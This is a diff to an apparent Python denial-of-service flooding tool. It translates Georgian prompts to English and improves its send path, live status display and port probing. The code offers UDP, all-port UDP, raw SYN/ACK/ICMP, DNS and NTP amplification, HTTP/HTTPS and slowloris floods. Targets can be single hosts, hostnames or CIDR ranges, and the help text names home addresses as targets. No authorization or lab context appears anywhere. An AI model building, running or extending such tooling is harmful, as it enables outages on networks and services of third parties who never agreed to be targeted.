@@ -188,18 +188,18 @@ PORT_LEGEND = (
 )
 
 HELP_PANEL = (
-    "  ── ვექტორები ─────────────────────────────────────────────\n"
-    "  udp        L4   ღია UDP პორტი ან სახლის მისამართი (ყველა დახურული)\n"
-    "  udp-all    L4   შემთხვევითი პორტი ყოველ პაკეტზე — NAT-ცხრილის ზეწოლა\n"
-    "  syn        L4*  TCP SYN — Java Minecraft, ღია TCP სერვისი\n"
-    "  ack        L4*  TCP ACK — stateful firewall-ის გარშემო\n"
-    "  icmp       L3*  echo — ჰოსტის პასუხის ზეწოლა\n"
-    "  dns        AMP  DNS რეფლექტორები (:53)\n"
-    "  ntp        AMP  NTP monlist (:123) — ბევრ სერვერზე გამორთულია\n"
-    "  http       L7   სერვერის მუშა გზა, ღია 80/8080\n"
-    "  https      L7   იგივე 443/8443-ზე, TLS-ით\n"
-    "  slowloris  L7   დაცული კავშირები — ნაკლებ სტრიქონიან სერვერზე\n"
-    "  (* root / Administrator სჭირდება)\n"
+    "  ── VECTORS ─────────────────────────────────────────────\n"
+    "  udp        L4   open UDP port, or a home address (all closed)\n"
+    "  udp-all    L4   random port per packet — NAT table pressure\n"
+    "  syn        L4*  TCP SYN — Java Minecraft, open TCP service\n"
+    "  ack        L4*  TCP ACK — around a stateful firewall\n"
+    "  icmp       L3*  echo — pressure the host's reply path\n"
+    "  dns        AMP  DNS reflectors (:53)\n"
+    "  ntp        AMP  NTP monlist (:123) — disabled on many servers\n"
+    "  http       L7   the server's working path, open 80/8080\n"
+    "  https      L7   same over 443/8443, with TLS\n"
+    "  slowloris  L7   held connections — for few-thread servers\n"
+    "  (* needs root / Administrator)\n"
     + PORT_LEGEND
 )
 
@@ -247,7 +247,7 @@ def parse_target(raw):
         except ValueError:
             return None
         if net.num_addresses > 4096:
-            print(c(" CIDR ძალიან დიდია (მაქს. 4096 მისამართი).", CYAN))
+            print(c(" CIDR too large (max 4096 addresses).", CYAN))
             return None
         t.addrs = [str(x) for x in net.hosts()[:4096]]
         t.addr = t.addrs[0]
@@ -312,7 +312,7 @@ def resolve(t: Target):
         if infos:
             break
     if not infos:
-        print(c(f" hostname ვერ იძებნება: {t.host}", CYAN))
+        print(c(f" hostname cannot be resolved: {t.host}", CYAN))
         return False
     t.addr = infos[0][4][0]
     t.family = infos[0][0]
@@ -431,15 +431,15 @@ def run_probe(t: Target, user_port, timeout=0.35):
     ports = [p for p in PROBE_PORTS if t.family == socket.AF_INET or p < 65536]
     if user_port and user_port not in ports:
         ports.append(user_port)
-    print(c(" ზონდ-შემოწმება (0.35 წმ/პორტი, პარალელურად)…", DIM))
+    print(c(" probe check (0.35 s per port, parallel)…", DIM))
     res = probe_ports(addr, ports, timeout)
     open_p = [p for p in ports if res.get(p)]
     closed_p = [p for p in ports if not res.get(p)]
     if open_p:
-        print(c("  ღია: " + ", ".join(map(str, open_p)), CYAN))
+        print(c("  open: " + ", ".join(map(str, open_p)), CYAN))
     else:
-        print(c("  ღია პორტი არაფერია — ყველა დახურულია", CYAN))
-    print(c(f"  დახურული: {len(closed_p)} პორტი", DIM))
+        print(c("  no open ports — all are closed", CYAN))
+    print(c(f"  closed: {len(closed_p)} ports", DIM))
     return open_p
 
 
@@ -540,12 +540,21 @@ def kernel_tx_drops():
             ip_od = udp_sb = 0
             for line in open("/proc/net/snmp"):
                 f = line.split()
-                if len(f) >= 13 and f[0] == "Ip:":
-                    ip_od = int(f[12])
-                if len(f) >= 7 and f[0] == "Udp:":
-                    udp_sb = int(f[7])
+                if not f:
+                    continue
+                # first line of each block holds words, second holds numbers
+                if f[0] == "Ip:" and len(f) > 11:
+                    try:
+                        ip_od = int(f[11])  # Ip OutDiscards
+                    except ValueError:
+                        pass
+                elif f[0] == "Udp:" and len(f) > 5:
+                    try:
+                        udp_sb = int(f[6])  # Udp SndbufErrors
+                    except ValueError:
+                        pass
             return ip_od + udp_sb
-        except (OSError, ValueError, IndexError):
+        except OSError:
             return None
     try:
         iphlpapi = ctypes.windll.iphlpapi
@@ -651,6 +660,8 @@ def worker_l4(spec, counters, stop):
             lok = lref = lun = ldrop = lerr = 0
             last_flush = time.monotonic()
 
+    connected = (vector == "udp" and mode == "plain"
+                 and port_ring is None and bool(dst_port))
     socks = []
     for _ in range(streams):
         try:
@@ -666,6 +677,16 @@ def worker_l4(spec, counters, stop):
                                    socket.IPPROTO_UDP)
             sk.setblocking(False)
             sk.setsockopt(socket.SOL_SOCKET, socket.SO_SNDBUF, SND_BUF)
+            if connected:
+                if IS_WIN:
+                    try:
+                        sk.ioctl(0x80046D32, bytes(4))  # SIO_UDP_CONNRESET=0
+                    except OSError:
+                        pass
+                try:
+                    sk.connect((addr, dst_port))
+                except OSError:
+                    connected = False
             socks.append(sk)
         except OSError:
             pass
@@ -701,12 +722,14 @@ def worker_l4(spec, counters, stop):
                     continue
             try:
                 if mode == "plain":
-                    if port_ring is None:
-                        p = dst_port
+                    if connected:
+                        sk.send(payload)
+                    elif port_ring is None:
+                        sk.sendto(payload, (addr, dst_port))
                     else:
                         p = port_ring[cursor % len(port_ring)]
                         cursor += 1
-                    sk.sendto(payload, (addr, p))
+                        sk.sendto(payload, (addr, p))
                 elif mode == "raw":
                     sk.sendto(ring[cursor % len(ring)], (addr, 0))
                     cursor += 1
@@ -939,27 +962,38 @@ def worker_l7(spec, counters, stop):
 
 # ---------------------------------------------------------------- run
 
-def verdict(ok, ref, unreach, drop, err, elapsed):
+def verdict(ok, ref, unreach, drop, err, elapsed, vector="udp"):
     tot = ok + ref + unreach + drop + err
     if tot < 16:
-        return "○ იწყება", DIM
-    if ok == 0 and (ref + unreach) == tot:
-        return "✕ ვერ — სამიზნე უარყოფს ყველაფერს", "38;2;255;120;120"
-    if ref + unreach > 0.5 * tot:
-        return "✕ ვერ — უმეტესობა უარყოფილია (დახურული პორტი?)", "38;2;255;120;120"
-    if ok > 0.995 * tot:
-        if ref + unreach == 0:
-            return "● ჩუმია — პაკეტები გადის, პასუხი არ არის", VIOLET
-        return "● ჯანმრთელი — პაკეტები ტოვებს", CYAN
+        return "○ starting", DIM
+    # 1) local send buffers full — our side is the cap, not the target
+    if drop > 0.5 * tot:
+        return "● degraded — local buffers full, lower pool or size", VIOLET
+    # 2) target actively refusing
+    if (ref + unreach) > 0.5 * tot:
+        return "✕ failing — majority refused (closed port / firewall)", RED
+    if ok == 0:
+        return "✕ failing — nothing lands", RED
+    acks = vector in L7_VECTORS  # L7 gives positive feedback; UDP/raw do not
+    # 3) nothing came back
+    if (ref + unreach) == 0:
+        if acks:
+            return "● healthy — requests landing", CYAN
+        return "● silent — packets leaving, no feedback channel", VIOLET
+    # 4) mostly landing, some refused
     if ok > 0.90 * tot:
-        return "● მოწყვლადი — ნაწილი უარყოფილი/დაკარგული", "38;2;120;180;255"
-    if ok > 0.5 * tot:
-        return "● დაზიანებული — მეტი დაკარგვა, რაღაც ჭერს აკეთებს", "38;2;180;140;255"
-    return "✕ ვერ — თითქმის ყველა უარყოფილია", "38;2;255;120;120"
+        return "● healthy — mostly landing, some refused", CYAN
+    # 5) heavy loss
+    if ok > 0.50 * tot:
+        return "● flaky — many refused / lost", "38;2;180;140;255"
+    return "✕ failing — almost nothing lands", RED
+
+
+_DRAW = {"w": 0, "started": False}
 
 
 def draw(mbps, pps, elapsed, total_bytes, peak, ok, ref, unreach,
-         drop, err, vtext, vcol, kpps, kern_drop):
+         drop, err, vtext, vcol, kpps, kern_drop, allports=False):
     peak_m = max(1.0, peak)
     filled = int(30 * min(1.0, mbps / (peak_m * 4)))
     bar = "█" * filled + "░" * (30 - filled)
@@ -968,17 +1002,28 @@ def draw(mbps, pps, elapsed, total_bytes, peak, ok, ref, unreach,
     local_note = " · local" if (kpps is None and mbps > 800) else ""
     l1 = "  %9.1f Mb/s %s  %7s pps sent%s" % (
         mbps, c(bar, BLUE), fmt(pps), local_note)
-    l2 = "  %02d:%02d · total %6.2f Gb · peak %6s · ok %6s · ref %6s · " \
+    refv = "n/a" if allports else fmt(ref)
+    l2 = "  %02d:%02d · total %6.2f Gb · peak %6s · ok %6s · ref %5s · " \
          "unreach %5s · drop %5s · err %4s  %s" % (
-             mm, ss, gb, fmt(peak), fmt(ok), fmt(ref), fmt(unreach),
+             mm, ss, gb, fmt(peak), fmt(ok), refv, fmt(unreach),
              fmt(drop), fmt(err), c(vtext, vcol))
+    if allports:
+        l2 += " · ref n/a (no ICMP feedback on all-ports)"
+    if not allports and (ok + ref + unreach + drop + err) > 1000 \
+            and drop > 0.5 * (ok + ref + unreach + drop + err):
+        l2 += " · hint: lower --pool or --size"
     if kpps is not None:
         l2 += "  · cap %dk pps ≈ %d Mbit/s" % (kpps, kpps * 12)
-    if kern_drop is not None:
-        l2 += "  · kern-drop %s" % fmt(kern_drop)
-    else:
-        l2 += "  · kern-drop n/a"
-    sys.stdout.write("\r" + l1 + "\r\n" + l2)
+    l2 += "  · kern-drop %s" % (
+        fmt(kern_drop) if kern_drop is not None else "n/a")
+    w = max(_DRAW["w"], len(l1), len(l2))
+    _DRAW["w"] = w
+    l1p = l1 + " " * max(0, w - len(l1))
+    l2p = l2 + " " * max(0, w - len(l2))
+    if _DRAW["started"] and sys.stdout.isatty():
+        sys.stdout.write("\033[1A")
+    sys.stdout.write("\r" + l1p + "\n" + l2p)
+    _DRAW["started"] = True
     sys.stdout.flush()
 
 
@@ -991,7 +1036,7 @@ def run(args, t, vector, port, size, streams, processes, kpps,
     ipv6 = t.family == socket.AF_INET6
     dst = t.addr
     if vector in AMP_VECTORS and not amp_target and ipv6:
-        print(c("  amplification მხოლოდ IPv4-ზე — ჩავრთავ direct.", CYAN))
+        print(c("  amplification is IPv4 only — enabling direct.", CYAN))
         amp_target = dst
 
     specs = []
@@ -1041,7 +1086,7 @@ def run(args, t, vector, port, size, streams, processes, kpps,
                  for sp in specs]
 
     print()
-    print(c("  იწყება: %s → %s:%s  (%d პროცესი × %d ნაკადი)" % (
+    print(c("  starting: %s -> %s:%s  (%d process x %d stream)" % (
         vector, dst, port if port else "all", processes, streams), BOLD))
     for p in procs:
         p.start()
@@ -1050,6 +1095,8 @@ def run(args, t, vector, port, size, streams, processes, kpps,
     kbase = kernel_tx_drops()
     peak = 0.0
     total = 0
+    _DRAW["w"] = 0
+    _DRAW["started"] = False
     try:
         while True:
             time.sleep(1.0)
@@ -1069,9 +1116,11 @@ def run(args, t, vector, port, size, streams, processes, kpps,
             kd = kernel_tx_drops()
             kdrop = (kd - kbase) if (kd is not None and kbase is not None) \
                 else None
-            vt, vc = verdict(ok, ref, un, dr, er, time.monotonic() - start)
+            allports = (port is None) or (vector == "udp-all")
+            vt, vc = verdict(ok, ref, un, dr, er,
+                             time.monotonic() - start, vector)
             draw(mbps, pps, time.monotonic() - start, total, peak, ok, ref,
-                 un, dr, er, vt, vc, kpps, kdrop)
+                 un, dr, er, vt, vc, kpps, kdrop, allports)
             if args.max_sec and time.monotonic() - start >= args.max_sec:
                 break
             if not any(p.is_alive() for p in procs) and \
@@ -1095,10 +1144,12 @@ def run(args, t, vector, port, size, streams, processes, kpps,
         total += ok + ref + un + dr + er
 
     el = time.monotonic() - start
-    vt, vc = verdict(total, ref, un, dr, er, el) if total else ("○", DIM)
+    allports = (port is None) or (vector == "udp-all")
+    vt, vc = (verdict(total, ref, un, dr, er, el, vector)
+              if total else ("○ starting", DIM))
     print()
-    print(c("  ═══ დასრულდა ═══", BOLD))
-    print("  დრო: %.1fs · სულ: %.2f Gb · პიკი: %s pps" % (
+    print(c("  ═══ FINISHED ═══", BOLD))
+    print("  time: %.1fs · total: %.2f Gb · peak: %s pps" % (
         el, total * size / 1e9, fmt(peak)))
     print("  ok %s · ref %s · unreach %s · drop %s · err %s" % (
         fmt(total), fmt(ref), fmt(un), fmt(dr), fmt(er)))
@@ -1132,6 +1183,8 @@ def build_parser():
     ap.add_argument("--amp-target", help="send amp traffic directly here")
     ap.add_argument("--probe-only", action="store_true",
                     help="probe ports and exit")
+    ap.add_argument("--no-probe", action="store_true",
+                    help="skip the preflight port probe")
     ap.add_argument("--mmsg", action="store_true",
                     help="Linux only: use sendmmsg for fixed-port udp")
     ap.add_argument("-y", action="store_true",
@@ -1159,13 +1212,13 @@ def main():
     # target
     raw_t = args.target
     if not raw_t and interactive:
-        raw_t = ask(c(" მიზანი (IP, hostname, CIDR): ", CYAN), "")
+        raw_t = ask(c(" target (IP, hostname, CIDR): ", CYAN), "")
     if not raw_t:
-        print(c("  მიზანი არ არის მითითებული — გასვლა.", DIM))
+        print(c("  no target given — exiting.", DIM))
         return
     t = parse_target(raw_t)
     if t is None:
-        print(c("  არასწორი მიზანი: %s" % raw_t, CYAN))
+        print(c("  invalid target: %s" % raw_t, CYAN))
         return
 
     # SRV
@@ -1179,7 +1232,7 @@ def main():
                 t = t2
             t.port = sport
             port = sport
-            print(c("  port ავტომატურად: %d" % sport, CYAN))
+            print(c("  port auto: %d" % sport, CYAN))
 
     if t.port is not None and port is None:
         port = t.port
@@ -1187,18 +1240,18 @@ def main():
     if not resolve(t):
         return
     if t.addrs:
-        print(c("  CIDR: %d მისამართი, ყოველ პაკეტზე სხვა მისამართი"
+        print(c("  CIDR: %d addresses, a different address per packet"
                 % len(t.addrs), DIM))
 
     # port prompt
     if port is None and not (t.addrs) and interactive:
-        v = ask(c(" პორტი [Enter = ყველა 65535]: ", CYAN), "")
+        v = ask(c(" port [Enter = all 65535]: ", CYAN), "")
         try:
             port = int(v)
         except ValueError:
             port = None
         if port is not None and not (1 <= port <= 65535):
-            print(c("  პორტი არასწორია — ყველა პორტი.", DIM))
+            print(c("  invalid port — using all ports.", DIM))
             port = None
     print(c(PORT_LEGEND, DIM))
 
@@ -1211,7 +1264,7 @@ def main():
     vector = args.vector
     if not vector and interactive:
         sug = suggest_vector(port or 0)
-        v = ask(c(" ვექტორი [Enter = %s]: " % sug, CYAN), "")
+        v = ask(c(" vector [Enter = %s]: " % sug, CYAN), "")
         vector = v or sug
         if vector not in ("udp", "udp-all", "syn", "ack", "icmp",
                           "dns", "ntp", "http", "https", "slowloris"):
@@ -1228,10 +1281,10 @@ def main():
 
     if vector in L7_VECTORS and port is None:
         port = 80
-        print(c("  L7-ს პორტი სჭირდება — 80.", DIM))
+        print(c("  L7 needs a port — using 80.", DIM))
     if vector in AMP_VECTORS and t.family == socket.AF_INET6 \
             and not args.amp_target:
-        print(c("  amp direct-ზე გადადის (IPv6).", DIM))
+        print(c("  amp falls back to direct (IPv6).", DIM))
 
     # size / streams / processes
     default_streams = 16 if vector in L7_VECTORS else min(CORES, 16)
@@ -1244,7 +1297,7 @@ def main():
         default_procs = min(CORES, 8)
     size = args.size
     if size is None and interactive and not skip_prompts:
-        size = ask_int(c(" პაკეტის ზომა, bytes [Enter = %d]: " % MTU, CYAN),
+        size = ask_int(c(" packet size, bytes [Enter = %d]: " % MTU, CYAN),
                        MTU, 16, MAX_SIZE)
     if size is None:
         size = MTU
@@ -1255,14 +1308,14 @@ def main():
 
     streams = args.threads or args.pool
     if streams is None and not skip_prompts:
-        streams = ask_int(c(" ნაკადები პროცესზე [Enter = %d]: "
+        streams = ask_int(c(" streams per process [Enter = %d]: "
                              % default_streams, CYAN), default_streams, 1, 256)
     if streams is None:
         streams = default_streams
 
     processes = args.processes
     if processes is None and not skip_prompts:
-        processes = ask_int(c(" პროცესები [Enter = %d]: " % default_procs,
+        processes = ask_int(c(" processes [Enter = %d]: " % default_procs,
                               CYAN), default_procs, 1, 32)
     if processes is None:
         processes = default_procs
@@ -1270,30 +1323,30 @@ def main():
     kpps = args.kpps
 
     # probe
-    if not t.addrs:
+    if not t.addrs and not args.no_probe:
         probe = run_probe(t, port)
         if args.probe_only:
             return
         if not probe and vector not in ("udp", "udp-all", "slowloris") \
                 and vector not in RAW_VECTORS:
-            print(c("  ყველა დახურულია — L7/Raw კი მუშაობს, მაგრამ "
-                    "UDP ყველა-პორტზე ეფექტური არის.", DIM))
+            print(c("  all closed — L7/Raw still work, but "
+                    "UDP is effective on all ports.", DIM))
         if not probe and port is not None and vector in ("udp", "syn", "ack",
                                                           "icmp"):
-            print(c("  ყველა პორტი დახურულია — გადადიყენ ყველა-პორტზე "
+            print(c("  all ports closed — switching to all-ports "
                     "(udp-all).", CYAN))
             if skip_prompts:
                 vector = "udp-all"
                 port = None
             else:
-                v = ask(c("  გადავიდე ყველა-პორტზე? [Enter = კი] ", CYAN),
+                v = ask(c("  switch to all-ports? [Enter = yes] ", CYAN),
                         "y")
                 if v.lower() not in ("n", "no"):
                     vector = "udp-all"
                     port = None
 
     print()
-    print(c("  ── შეჯამება ─────────────────────────────", BOLD))
+    print(c("  ── summary ─────────────────────────────", BOLD))
     print("  target   : %s%s" % (
         t.label, ":port" if port is None else ""))
     print("  address  : %s:%s" % (t.addr, port if port else "all"))
@@ -1303,17 +1356,17 @@ def main():
     if kpps:
         print("  cap      : %d kpps ≈ %d Mbit/s" % (kpps, kpps * 12))
     if vector in RAW_VECTORS and not raw_available():
-        print(c("  WARNING: raw მოუწვდომელია — UDP-ზე გადავა. "
+        print(c("  WARNING: raw unavailable — falling back to UDP. "
                 "run as Administrator.", CYAN))
-    print(c("  Ctrl+C — გაჩერება", DIM))
+    print(c("  Ctrl+C — stop", DIM))
     print()
 
     if skip_prompts:
         go = "y"
     else:
-        go = ask(c("  დაიწყებ? [Enter = კი] ", CYAN), "y")
+        go = ask(c("  start? [Enter = yes] ", CYAN), "y")
         if go.lower() in ("n", "no"):
-            print(c("  გაუქმებულია.", DIM))
+            print(c("  cancelled.", DIM))
             return
 
     cursor_hide()
